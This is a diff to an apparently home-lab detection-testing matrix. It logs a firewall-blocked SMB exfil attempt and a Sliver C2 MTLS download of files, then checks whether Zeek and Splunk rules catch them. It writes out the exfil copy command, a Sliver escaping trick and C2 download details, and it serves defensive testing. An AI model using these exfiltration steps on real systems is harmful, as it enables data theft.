@@ -3549,6 +3549,64 @@ Rule triggered on two conditions simultaneously: `like(task_command,"%\\Temp\\%"
 | ---- | ------ | ---- |
 | `#9` Scheduled Task Persistence (THEPUNISHER) | Rule fires; 1 of 1; `\WindowsDefenderScan` task created by `frankcastle` running implant from `C:\Temp` as SYSTEM; both detection conditions satisfied | M |
 
+## Phase 11 - SMB Exfil Attempt (Blocked by Firewall GPO) - measured 4 Dec 2026
+
+**Technique.** `copy` to `\\SPIDERMAN\BenignShare` from THEPUNISHER frankcastle session. Firewall GPO `MARVEL-Firewall-Baseline` rule `Block-SPIDERMAN-SMB` blocks outbound TCP 445 from THEPUNISHER to SPIDERMAN.
+
+**Execution.** Sliver `execute -o` with 4-backslash encoding to bypass Sliver backslash stripping (2 backslashes become 1 after Sliver strips them):
+
+```
+copy C:\Users\frankcastle\Desktop\secret_data.txt \\\\SPIDERMAN\BenignShare\
+```
+
+Result: `0 file(s) copied. The network path was not found.`
+
+**Firewall block confirmed.** No SMB connection established. The rule worked as designed.
+
+**Zeek visibility.** A blocked TCP SYN would appear in Zeek conn.log as state S0 (SYN sent, no SYN-ACK) to 192.168.182.138:445. No Splunk rule reads connection-state anomalies on internal SMB traffic, so the blocked attempt is logged but unalerted.
+
+**Phase 11 verdict.**
+
+| Cell | Result | Mark |
+| ---- | ------ | ---- |
+| Firewall GPO (`Block-SPIDERMAN-SMB`) | Blocks successfully; `copy` returns "The network path was not found"; 0 files transferred; Sliver backslash stripping exposed as artifact (must use 4 backslashes in `execute` to get 2 on target) | M |
+| `#15` Large Outbound Transfer | Silent - correct; SMB blocked before data leaves THEPUNISHER | M |
+
+## Phase 12 - C2 Exfil via Sliver MTLS Download - measured 4 Dec 2026
+
+**Technique.** Sliver `download` command over persistent MTLS channel (port 443) to Kali C2 (192.168.182.133). Two files:
+
+- `ntoskrnl.exe` from SPIDERMAN `C:\Windows\System32` via SYSTEM session `3c67a8c9` - 10,859,424 bytes (10.3 MB)
+- `secret_data.txt` from THEPUNISHER `C:\Users\frankcastle\Desktop` via frankcastle session `43eabd96` - 5,242,880 bytes (5 MB)
+
+**Zeek telemetry.** `sourcetype=zeek source="*/conn.log"`. 192.168.182.137 (THEPUNISHER) sends 60-83 MB per 10-minute bucket to 192.168.182.133:443 throughout the session. Fields `orig_bytes`, `resp_bytes`, `duration` are not extracted by the Zeek forwarder configuration; rule `#15` compensates with a positional `rex` on `_raw`.
+
+Attribution query (per-destination, 4-hour window, benign ports excluded):
+
+| resp_h | resp_p | Total | MB |
+| ------ | ------ | ----- | -- |
+| 192.168.182.133 | 443 | 1,780,681,765 bytes | **1,698 MB** |
+| 192.168.182.131 | 9997 | 37,987,610 bytes | 36 MB |
+
+One internal destination receives 1,698 MB - unambiguous C2 signal in attribution.
+
+**Rule `#15` - fires, but on every bucket.**
+
+| `_time` | orig_h | MB out | dest_ips | Ports |
+| ------- | ------ | ------ | -------- | ----- |
+| 17:30 | 192.168.182.137 | 77.83 | 192.168.182.133, 98.66.133.184 | 443 |
+| 17:40 | 192.168.182.137 | 72.07 | 192.168.182.133, 20.184.175.9 | 443 |
+
+Rule fires on 25 of 25 buckets for THEPUNISHER. Firing is driven by the persistent Sliver MTLS beacon (60-83 MB/10 min of cumulative C2 traffic), not by the specific file downloads. The 5 MB `secret_data.txt` is below the 10 MB/10 min threshold and is undetectable at the current threshold level. The 10.3 MB `ntoskrnl.exe` from SPIDERMAN does not appear as a standalone bucket - the persistent MTLS connection accumulates bytes across the entire session and Zeek writes the final conn.log entry only at connection teardown.
+
+**Comparison with v3 (CASE-06).** In v3, exfil was 15 MB and 55 MB via HTTP PUT on port 8080 - visible as distinct large flows within a 10-minute window. In v4, Sliver MTLS downloads ride a persistent port 443 connection alongside continuous C2 traffic. The rule fires on both but for different reasons: v3 fires on the transfer; v4 fires on the channel.
+
+**Phase 12 verdict.**
+
+| Cell | Result | Mark |
+| ---- | ------ | ---- |
+| `#15` Large Outbound Transfer | Fires continuously; 25 of 25 buckets for THEPUNISHER exceed 10 MB threshold; firing driven by persistent Sliver MTLS beacon, not by specific file download; attribution query isolates 192.168.182.133:443 at 1,698 MB total - the C2 IP is the dominant destination by three orders of magnitude; individual file downloads not distinguishable from channel noise in conn.log | M |
+
 ## Still owed to this matrix
 
 **New, from bundles 4a and 4b - a rule on the NTLM path, in both directions.** Lever 4 prevents RC4
